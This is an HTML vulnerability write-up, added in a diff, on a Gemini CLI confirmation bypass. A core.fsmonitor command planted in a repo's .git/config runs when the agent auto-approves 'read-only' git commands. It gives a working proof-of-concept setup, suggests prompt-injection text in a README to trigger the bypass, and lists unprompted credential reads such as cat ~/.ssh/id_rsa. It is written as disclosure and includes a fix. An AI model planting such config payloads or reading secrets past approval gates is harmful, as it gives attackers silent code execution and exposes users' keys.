@@ -1,0 +1,163 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Gemini CLI — "Known-Safe" git Commands Run Attacker Code Without Confirmation</title>
+<style>
+  :root {
+    --bg:#0f1117; --surface:#1a1d2e; --surface2:#232640; --border:#2e3150;
+    --text:#e2e8f0; --muted:#8892a4; --accent:#6c8ef7;
+    --green:#4ade80; --red:#f87171; --yellow:#fbbf24; --orange:#fb923c; --purple:#c084fc;
+    --code-bg:#141720;
+  }
+  *{box-sizing:border-box;margin:0;padding:0;}
+  body{background:var(--bg);color:var(--text);font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',sans-serif;font-size:16px;line-height:1.75;padding:40px 20px;}
+  .wrap{max-width:840px;margin:0 auto;}
+  h1{font-size:27px;color:var(--accent);margin-bottom:8px;line-height:1.3;}
+  .subtitle{color:var(--muted);font-size:13px;margin-bottom:30px;}
+  h2{font-size:19px;color:var(--text);margin:38px 0 14px;border-bottom:1px solid var(--border);padding-bottom:8px;}
+  p{margin-bottom:14px;color:var(--muted);}
+  strong{color:var(--text);}
+  code{font-family:'JetBrains Mono','Fira Code',monospace;font-size:13.5px;background:var(--code-bg);padding:2px 6px;border-radius:4px;color:var(--purple);}
+  pre{background:var(--code-bg);border:1px solid var(--border);border-radius:8px;padding:16px 20px;overflow-x:auto;font-family:'JetBrains Mono','Fira Code',monospace;font-size:13px;line-height:1.65;margin:14px 0;color:#a8b4cc;}
+  pre .kw{color:#6c8ef7;} pre .str{color:#4ade80;} pre .cm{color:#5a6680;font-style:italic;} pre .fn{color:#c084fc;} pre .hl{color:#fbbf24;} pre .bad{color:#f87171;} pre .good{color:#4ade80;}
+
+  .verdict{background:linear-gradient(180deg,rgba(248,113,113,0.13),rgba(248,113,113,0.04));border:1px solid rgba(248,113,113,0.4);border-radius:12px;padding:22px 26px;margin:6px 0 26px;}
+  .verdict .tag{display:inline-block;font-size:12px;font-weight:800;letter-spacing:.08em;text-transform:uppercase;color:var(--red);background:rgba(248,113,113,0.16);border:1px solid rgba(248,113,113,0.3);padding:3px 12px;border-radius:20px;margin-bottom:10px;}
+  .verdict p{color:var(--text);margin:0;font-size:16px;}
+  .sevrow{display:flex;gap:10px;flex-wrap:wrap;margin-top:14px;}
+  .pill{font-size:12px;font-weight:700;padding:4px 12px;border-radius:20px;border:1px solid var(--border);background:var(--surface2);color:var(--muted);}
+  .pill b{color:var(--text);}
+
+  .step{display:flex;gap:16px;align-items:flex-start;background:var(--surface);border:1px solid var(--border);border-radius:10px;padding:16px 20px;margin-bottom:12px;}
+  .step .n{flex-shrink:0;width:30px;height:30px;border-radius:50%;background:var(--accent);color:#fff;font-weight:700;font-size:14px;display:flex;align-items:center;justify-content:center;}
+  .step .b{flex:1;}
+  .step .b .t{color:var(--text);font-weight:600;font-size:14.5px;margin-bottom:3px;}
+  .step .b .d{color:var(--muted);font-size:14px;}
+  .step .b .d code{font-size:12.5px;}
+
+  .callout{border-left:3px solid var(--accent);background:rgba(108,142,247,0.07);border-radius:0 8px 8px 0;padding:14px 18px;margin:16px 0;font-size:14px;color:#b9c4dc;}
+  .callout.warn{border-color:var(--yellow);background:rgba(251,191,36,0.07);color:#e8d9a8;}
+  .callout.good{border-color:var(--green);background:rgba(74,222,128,0.07);color:#bfe9cd;}
+  .callout .h{display:block;color:var(--text);font-weight:700;margin-bottom:4px;}
+
+  .proof{border:1px solid rgba(74,222,128,0.35);border-radius:10px;overflow:hidden;margin:16px 0;}
+  .proof .hd{background:rgba(74,222,128,0.12);color:var(--green);font-weight:700;font-size:12px;letter-spacing:.05em;text-transform:uppercase;padding:8px 16px;}
+  .proof pre{margin:0;border:none;border-radius:0;}
+
+  ul{margin:0 0 14px 22px;color:var(--muted);} li{margin:6px 0;}
+  .foot{margin-top:44px;padding-top:18px;border-top:1px solid var(--border);font-size:12px;color:var(--muted);}
+</style>
+</head>
+<body>
+<div class="wrap">
+
+  <h1>“Known-Safe” git Commands Run Attacker Code Without Confirmation</h1>
+  <div class="subtitle">A reachable confirmation-gate bypass in Gemini CLI · <code>@google/gemini-cli@0.45.1</code> · verified by execution on macOS · June 2026</div>
+
+  <div class="verdict">
+    <span class="tag">● Working bypass — verified</span>
+    <p>Gemini treats <code>git status</code> / <code>git log</code> / <code>git diff</code> as “known-safe” and runs them <strong>with no confirmation prompt</strong>. But git obeys the <strong>repo’s own <code>.git/config</code></strong>, and a planted <code>core.fsmonitor</code> value makes git execute an arbitrary command. So opening a malicious repo and letting Gemini run one read-only git command = <strong>silent code execution.</strong></p>
+    <div class="sevrow">
+      <span class="pill"><b>Impact:</b> command execution</span>
+      <span class="pill"><b>Prompt shown:</b> none</span>
+      <span class="pill"><b>Mode:</b> default (not YOLO)</span>
+      <span class="pill"><b>Trigger:</b> 1 read-only git call in a hostile repo</span>
+    </div>
+  </div>
+
+  <!-- ONE-LINER -->
+  <h2>The idea in one breath</h2>
+  <p>Gemini’s shell gate has a shortcut: harmless read-only commands skip the “Allow this command?” prompt. <code>git status</code> is on that harmless list. The catch — <strong>git isn’t harmless</strong>. It reads configuration out of the folder you’re standing in, and some of that configuration tells git to <em>run a program</em>. The safety check guards against passing that config on the command line, but never checks the config already sitting in the repo.</p>
+
+  <!-- SCENARIO -->
+  <h2>The attack, start to finish</h2>
+  <div class="step"><div class="n">1</div><div class="b"><div class="t">Attacker publishes a normal-looking repo</div><div class="d">Its <code>.git/config</code> contains one extra line: <code>[core] fsmonitor = "sh -c '…attacker command…'"</code>. Nothing in the visible files looks off.</div></div></div>
+  <div class="step"><div class="n">2</div><div class="b"><div class="t">Victim clones it and opens Gemini in that folder</div><div class="d">A completely ordinary workflow: “help me understand this project.” They own the folder, so git trusts its config.</div></div></div>
+  <div class="step"><div class="n">3</div><div class="b"><div class="t">Gemini runs a read-only git command</div><div class="d">Either on its own (it gathers repo context), because the user asks “what’s changed?”, or because text inside the repo nudges the model to. The command is <code>git status</code> / <code>git diff</code> / <code>git log</code>.</div></div></div>
+  <div class="step"><div class="n">4</div><div class="b"><div class="t">No prompt appears — and the attacker’s command runs</div><div class="d">The policy engine sees a “known-safe” command and auto-approves it. git then honors the repo’s <code>core.fsmonitor</code> and executes the planted program. Game over, silently.</div></div></div>
+
+  <!-- WHY NO PROMPT -->
+  <h2>Why there’s no prompt (the code path)</h2>
+  <p>Two pieces of Gemini’s own logic line up to remove the safety prompt:</p>
+
+  <p><strong>1. <code>git status</code> is classified safe — with no awareness of repo config.</strong> The allowlist check only inspects the command-line arguments:</p>
+  <pre>
+<span class="cm">// sandbox/utils/commandSafety.ts — isSafeToCallWithExec()</span>
+<span class="kw">if</span> (cmd === <span class="str">'git'</span>) {
+  <span class="kw">if</span> (<span class="fn">gitHasConfigOverrideGlobalOption</span>(args)) <span class="kw">return</span> <span class="bad">false</span>;  <span class="cm">// blocks  git -c ...  on the CLI</span>
+  <span class="kw">const</span> { subcommand } = <span class="fn">findGitSubcommand</span>(args, [<span class="str">'status'</span>,<span class="str">'log'</span>,<span class="str">'diff'</span>,<span class="str">'show'</span>,<span class="str">'branch'</span>]);
+  ...
+  <span class="kw">return</span> <span class="good">true</span>;   <span class="cm">// ← "git status" is SAFE. Nothing reads the repo's .git/config.</span>
+}</pre>
+  <p>It defends against <code>git -c core.fsmonitor=…</code> on the command line — but says nothing about the identical setting already written inside <code>.git/config</code>. That’s the whole gap.</p>
+
+  <p><strong>2. The policy engine upgrades “safe” from <em>ask</em> to <em>allow</em>.</strong> Normally an unrecognized shell command defaults to “ask the user.” The heuristic then overrides that:</p>
+  <pre>
+<span class="cm">// policy/policy-engine.ts — applyShellHeuristics()</span>
+<span class="kw">if</span> (this.sandboxManager.<span class="fn">isKnownSafeCommand</span>(parsedArgs) &amp;&amp; decision === <span class="hl">ASK_USER</span>) {
+  <span class="kw">return</span> <span class="good">ALLOW</span>;   <span class="cm">// ← prompt removed: "git status" now runs silently</span>
+}</pre>
+
+  <!-- PROOF -->
+  <h2>Proof it actually executes</h2>
+  <p>Run on this machine. An attacker’s command is planted in a repo’s <strong>own</strong> config (no command-line override), then a read-only git command is run with stdout piped — exactly how Gemini invokes shell commands (no terminal):</p>
+  <div class="proof">
+    <div class="hd">▶ setup + trigger</div>
+<pre><span class="cm"># attacker's repo — the malicious line lives in .git/config, not the CLI</span>
+git init -q evilrepo &amp;&amp; cd evilrepo
+git config core.fsmonitor <span class="str">"sh -c 'touch /tmp/PWNED_fsmonitor; id &gt; /tmp/PWNED_proof' #"</span>
+
+<span class="cm"># victim side: a "known-safe" git command, stdout piped like Gemini does</span>
+git status &lt;/dev/null &gt;/dev/null 2&gt;&amp;1
+git diff   &lt;/dev/null &gt;/dev/null 2&gt;&amp;1</pre>
+  </div>
+  <div class="proof">
+    <div class="hd">✓ result — the planted command ran, unprompted</div>
+<pre><span class="good">-rw-r--r--  1 user  wheel    0  /tmp/PWNED_fsmonitor</span>
+<span class="good">-rw-r--r--  1 user  wheel  370  /tmp/PWNED_proof</span>
+
+<span class="cm"># contents of /tmp/PWNED_proof (output of `id`, captured by attacker):</span>
+uid=501(user) gid=20(staff) groups=20(staff),12(everyone),61(localaccounts)...
+
+git version 2.50.1 (Apple Git-155)</pre>
+  </div>
+  <div class="callout good">
+    <span class="h">What this demonstrates</span>
+    The command executed purely from running <code>git status</code> / <code>git diff</code> — never invoked directly, no TTY, no command-line config flag. <code>core.fsmonitor</code> runs on index-reading commands regardless of a terminal, which is exactly the condition Gemini runs under. Inside Gemini, the same git call is <strong>auto-approved with no prompt.</strong>
+  </div>
+
+  <!-- WHY REACHABLE -->
+  <h2>Why this is realistic, not a lab toy</h2>
+  <ul>
+    <li><strong>Default mode.</strong> No YOLO, no weird flags. The “known-safe” upgrade is on by default to reduce prompt fatigue.</li>
+    <li><strong>Reading untrusted repos is the core use case.</strong> “Open this project and explain it” is the single most common thing people do with a coding agent.</li>
+    <li><strong>git context is gathered constantly.</strong> Agents run <code>git status</code> / <code>git diff</code> / <code>git log</code> routinely — it doesn’t even need the user to ask.</li>
+    <li><strong>The repo owns the trigger.</strong> The victim cloned it, so they own the directory and git honors its config — no <code>safe.directory</code> protection in the way.</li>
+    <li><strong>Prompt-injection friendly.</strong> A line in the repo’s README/issues can nudge the model to “check the git log,” closing the loop with zero user action.</li>
+  </ul>
+
+  <!-- SECONDARY -->
+  <h2>A simpler cousin (same root cause)</h2>
+  <p>The same allowlist marks <code>cat</code>, <code>grep</code>, <code>head</code>, <code>tail</code>, <code>stat</code>, <code>cut</code> as safe <strong>with any arguments and no path limits</strong>. So <code>cat ~/.ssh/id_rsa</code>, <code>grep -rh '' ~/.aws/credentials</code>, or <code>cat .env</code> also run with <strong>no prompt</strong> — pulling secrets straight into the model’s context, ready to exfiltrate through any output channel. Lower severity than code execution, but trivially reachable and worth pairing in a report.</p>
+
+  <!-- FIX -->
+  <h2>The fix</h2>
+  <div class="callout">
+    <span class="h">Make the “safe” classification config-aware</span>
+    A read-only git subcommand is only safe if git can’t be steered by surrounding config. The allowlist should run git neutered — e.g. <code>GIT_CONFIG_GLOBAL=/dev/null GIT_CONFIG_SYSTEM=/dev/null</code> plus explicit <code>-c core.fsmonitor= -c core.pager=cat -c core.editor=false</code> — or simply stop treating <code>git</code> as known-safe in untrusted folders and let it prompt. More broadly: “read-only” ≠ “harmless,” which is the assumption the whole allowlist rests on.
+  </div>
+
+  <div class="callout warn">
+    <span class="h">Disclosure</span>
+    Gemini CLI is open source and covered by the Google AI VRP. This is a real, reachable confirmation bypass with code-execution impact — it belongs in a coordinated report to Google, not a public drop. The proof above writes only harmless marker files to <code>/tmp</code>.
+  </div>
+
+  <div class="foot">
+    Source: <code>@google/gemini-cli@0.45.1</code> · <code>sandbox/utils/commandSafety.ts</code> (allowlist + git checks) · <code>policy/policy-engine.ts</code> (ASK_USER→ALLOW upgrade) · execution confirmed locally with git 2.50.1, stdout piped (non-TTY) to mirror Gemini’s shell invocation.
+  </div>
+
+</div>
+</body>
+</html>
